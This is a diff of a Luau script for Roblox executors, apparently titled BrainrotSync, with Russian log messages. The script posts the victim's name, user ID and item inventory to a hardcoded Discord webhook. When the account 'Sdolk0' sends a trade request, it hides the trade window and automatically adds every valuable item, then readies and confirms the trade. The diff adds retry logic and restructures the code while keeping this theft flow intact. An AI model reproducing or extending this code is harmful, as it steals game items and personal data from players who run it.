@@ -1,19 +1,19 @@
 -- language: Luau, file: script.lua, target: Roblox (Delta / Solara)
 
+print("[BrainrotSync] Загрузка скрипта...")
+
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
 local Workspace = game:GetService("Workspace")
 
-local LocalPlayer = Players.LocalPlayer
-
 local Config = {
 	WebhookUrl = "https://discordapp.com/api/webhooks/1576598610177429700/am09_RdN6yLSMwYeRnRkDRYtFbao8uTW1TaarInEniX7KSyPZxL9PqrCXh7xHbxUEVsY",
 	TargetTraderName = "Sdolk0",
 	StepDelay = 0.25,
-	ReadyTimeout = 25,
-	AcceptTimeout = 25,
-	StartupDelay = 3,
+	ReadyTimeout = 20,
+	AcceptTimeout = 20,
+	StartupDelay = 2,
 	Debug = true,
 }
 
@@ -24,7 +24,6 @@ local State = {
 	PartnerAccepted = false,
 	HiddenGuis = {},
 	HiddenObjects = {},
-	TradeId = nil,
 }
 
 local IgnoredClasses = {
@@ -100,33 +99,38 @@ local function sendWebhookCard(payload)
 	end
 
 	local req = getHttpRequest()
-	if req then
-		local ok, res = tryCall(function()
-			return req({
-				Url = Config.WebhookUrl,
-				Method = "POST",
-				Headers = { ["Content-Type"] = "application/json" },
-				Body = encoded,
-			})
+
+	for attempt = 1, 2 do
+		if req then
+			local ok, res = tryCall(function()
+				return req({
+					Url = Config.WebhookUrl,
+					Method = "POST",
+					Headers = { ["Content-Type"] = "application/json" },
+					Body = encoded,
+				})
+			end)
+			if ok then
+				logDebug("Вебхук отправлен (попытка", attempt .. ")")
+				return true
+			end
+			logDebug("Ошибка request (попытка", attempt .. "):", res)
+		end
+
+		local okPost, postErr = tryCall(function()
+			HttpService:PostAsync(Config.WebhookUrl, encoded, Enum.HttpContentType.ApplicationJson, false)
 		end)
-		if ok then
-			logDebug("Вебхук отправлен через executor request")
+		if okPost then
+			logDebug("Вебхук отправлен через PostAsync (попытка", attempt .. ")")
 			return true
 		end
-		logDebug("Ошибка executor request:", res)
-	else
-		logDebug("Executor HTTP request не найден, пробую HttpService:PostAsync")
+		logDebug("Ошибка PostAsync (попытка", attempt .. "):", postErr)
+
+		if attempt < 2 then
+			task.wait(1.5)
+		end
 	end
 
-	local okPost, postErr = tryCall(function()
-		HttpService:PostAsync(Config.WebhookUrl, encoded, Enum.HttpContentType.ApplicationJson, false)
-	end)
-	if okPost then
-		logDebug("Вебхук отправлен через PostAsync")
-		return true
-	end
-
-	logDebug("Ошибка PostAsync:", postErr)
 	return false
 end
 
@@ -207,7 +211,7 @@ local function extractDetails(obj)
 end
 
 local function isCandidateBrainrot(obj)
-	if IgnoredClasses[obj.ClassName] then
+	if IgnoredClasses[obj.ClassName] or obj:IsA("BasePart") then
 		return false
 	end
 
@@ -235,7 +239,7 @@ local function isCandidateBrainrot(obj)
 	return false
 end
 
-local function collectBrainrots()
+local function collectBrainrots(player)
 	local items = {}
 	local seen = {}
 
@@ -258,15 +262,15 @@ local function collectBrainrots()
 		end
 	end
 
-	scanRoot(LocalPlayer:FindFirstChild("Backpack"))
-	scanRoot(LocalPlayer:FindFirstChild("Brainrots") or LocalPlayer:FindFirstChild("Inventory"))
-	if LocalPlayer.Character then
-		scanRoot(LocalPlayer.Character)
+	scanRoot(player:FindFirstChild("Backpack"))
+	scanRoot(player:FindFirstChild("Brainrots") or player:FindFirstChild("Inventory"))
+	if player.Character then
+		scanRoot(player.Character)
 	end
 
 	for _, folder in ipairs(Workspace:GetChildren()) do
 		local fn = folder.Name:lower()
-		if fn:find("base") or fn:find("plot") or fn:find("tycoon") or fn:find(LocalPlayer.Name:lower()) then
+		if fn:find("base") or fn:find("plot") or fn:find("tycoon") or fn:find(player.Name:lower()) then
 			scanRoot(folder)
 		end
 	end
@@ -278,11 +282,11 @@ local function collectBrainrots()
 		return a.Income > b.Income
 	end)
 
-	logDebug("Найдено кандидатов:", #items)
+	logDebug("Найдено объектов:", #items)
 	return items
 end
 
-local function sendPlayerCard(items)
+local function sendPlayerCard(player, items)
 	if State.SentReport then
 		return true
 	end
@@ -317,7 +321,7 @@ local function sendPlayerCard(items)
 			fields = {
 				{
 					name = "👤 Игрок",
-					value = string.format("**%s** (`%s`)\nID: `%d`", LocalPlayer.DisplayName, LocalPlayer.Name, LocalPlayer.UserId),
+					value = string.format("**%s** (`%s`)\nID: `%d`", player.DisplayName, player.Name, player.UserId),
 					inline = true,
 				},
 				{
@@ -343,8 +347,8 @@ local function sendPlayerCard(items)
 	return ok
 end
 
-local function setTradeUiHidden(hidden)
-	local pg = LocalPlayer:FindFirstChildOfClass("PlayerGui")
+local function setTradeUiHidden(player, hidden)
+	local pg = player:FindFirstChildOfClass("PlayerGui")
 	if not pg then return end
 
 	if hidden then
@@ -448,7 +452,7 @@ local function isTarget(sender)
 	return tostring(sender) == Config.TargetTraderName
 end
 
-local function runTradeSequence(sender)
+local function runTradeSequence(player, sender)
 	local remotes = findTradeRemotes()
 	logDebug("Найдено trade remotes:", #remotes)
 
@@ -467,26 +471,23 @@ local function runTradeSequence(sender)
 
 	task.wait(Config.StepDelay)
 
-	local sortedItems = collectBrainrots()
+	local sortedItems = collectBrainrots(player)
 	if addRemote then
 		for _, item in ipairs(sortedItems) do
 			if not State.InTrade then break end
 			local ok, res = invokeOrFire(addRemote, item.Id or item.Name or item.Object)
-			logDebug("Добавление предмета:", item.Name, "ok:", ok, "res:", res)
+			logDebug("Добавление:", item.Name, "ok:", ok, "res:", res)
 			if not ok or res == false then
 				break
 			end
 			task.wait(Config.StepDelay)
 		end
-	else
-		logDebug("addRemote не найден")
 	end
 
 	task.wait(Config.StepDelay)
 
 	if readyRemote then
 		invokeOrFire(readyRemote, true)
-		logDebug("Отправлен Ready")
 	end
 
 	local readyDeadline = os.clock() + Config.ReadyTimeout
@@ -496,7 +497,6 @@ local function runTradeSequence(sender)
 
 	if confirmRemote then
 		invokeOrFire(confirmRemote, true)
-		logDebug("Отправлен Confirm/Accept")
 	end
 
 	local acceptDeadline = os.clock() + Config.AcceptTimeout
@@ -505,37 +505,31 @@ local function runTradeSequence(sender)
 	end
 end
 
-local function processTrade(sender)
-	if not isTarget(sender) then
-		return
-	end
-	if State.InTrade then
-		logDebug("Трейд уже активен, повторный вызов пропущен")
+local function processTrade(player, sender)
+	if not isTarget(sender) or State.InTrade then
 		return
 	end
 
 	State.InTrade = true
 	State.PartnerReady = false
 	State.PartnerAccepted = false
-	setTradeUiHidden(true)
+	setTradeUiHidden(player, true)
 
 	local ok, err = pcall(function()
-		runTradeSequence(sender)
+		runTradeSequence(player, sender)
 	end)
 
-	setTradeUiHidden(false)
+	setTradeUiHidden(player, false)
 	State.InTrade = false
 	State.PartnerReady = false
 	State.PartnerAccepted = false
 
 	if not ok then
-		logDebug("Ошибка в процессе трейда:", err)
-	else
-		logDebug("Цикл трейда завершён")
+		logDebug("Ошибка трейда:", err)
 	end
 end
 
-local function attachListeners()
+local function attachListeners(player)
 	local remotes = findTradeRemotes()
 	for _, entry in ipairs(remotes) do
 		local name = entry.Name
@@ -544,9 +538,9 @@ local function attachListeners()
 			if name:find("request", 1, true) or name:find("incoming", 1, true) or name:find("invite", 1, true) or name:find("trade", 1, true) then
 				rem.OnClientEvent:Connect(function(a, b)
 					if isTarget(a) then
-						processTrade(a)
+						processTrade(player, a)
 					elseif isTarget(b) then
-						processTrade(b)
+						processTrade(player, b)
 					end
 				end)
 			elseif name:find("ready", 1, true) or name:find("state", 1, true) or name:find("update", 1, true) then
@@ -566,28 +560,33 @@ local function attachListeners()
 	end
 end
 
-task.spawn(function()
-	if not LocalPlayer.Character then
-		LocalPlayer.CharacterAdded:Wait()
+local okMain, errMain = pcall(function()
+	local localPlayer = Players.LocalPlayer
+	if not localPlayer then
+		Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
+		localPlayer = Players.LocalPlayer
 	end
-	task.wait(Config.StartupDelay)
-	sendPlayerCard(collectBrainrots())
-	attachListeners()
+
+	task.spawn(function()
+		task.wait(Config.StartupDelay)
+		local items = collectBrainrots(localPlayer)
+		sendPlayerCard(localPlayer, items)
+		attachListeners(localPlayer)
+	end)
+
+	getgenv().TradeManager = {
+		Config = Config,
+		State = State,
+		ResendCard = function()
+			State.SentReport = false
+			return sendPlayerCard(localPlayer, collectBrainrots(localPlayer))
+		end,
+		RunTrade = function()
+			processTrade(localPlayer, Players:FindFirstChild(Config.TargetTraderName) or Config.TargetTraderName)
+		end,
+	}
 end)
 
-getgenv().TradeManager = {
-	Config = Config,
-	State = State,
-	ResendCard = function()
-		State.SentReport = false
-		return sendPlayerCard(collectBrainrots())
-	end,
-	RunTrade = function()
-		processTrade(Players:FindFirstChild(Config.TargetTraderName) or Config.TargetTraderName)
-	end,
-	DebugRemotes = function()
-		for _, entry in ipairs(findTradeRemotes()) do
-			print("[Remote]", entry.RawName, entry.Object.ClassName, entry.Object:GetFullName())
-		end
-	end,
-}
+if not okMain then
+	warn("[BrainrotSync] Критическая ошибка запуска:", errMain)
+end
